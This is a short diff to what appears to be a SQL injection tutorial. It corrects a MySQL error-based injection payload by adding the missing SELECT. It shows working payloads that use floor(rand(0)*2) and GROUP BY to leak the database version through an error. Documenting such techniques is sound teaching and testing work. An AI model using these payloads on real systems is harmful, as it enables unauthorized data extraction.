@@ -55,7 +55,7 @@ To feel it a little bit more, here is another query which will raise the same er
 > `SELECT COUNT(*),floor(rand(0)*2)x FROM information_schema.tables GROUP BY x;`
 
 Example of injection:
-> `1' UNION NULL,concat_ws(0x3a,version(),floor(rand(0)*2))x FROM information_schema.tables GROUP BY x HAVING MIN(x) -- `
+> `1' UNION SELECT NULL,concat_ws(0x3a,version(),floor(rand(0)*2))x FROM information_schema.tables GROUP BY x HAVING MIN(x) -- `
 
 On postgreSQL: You can raise an error by sending this kind of query:
 
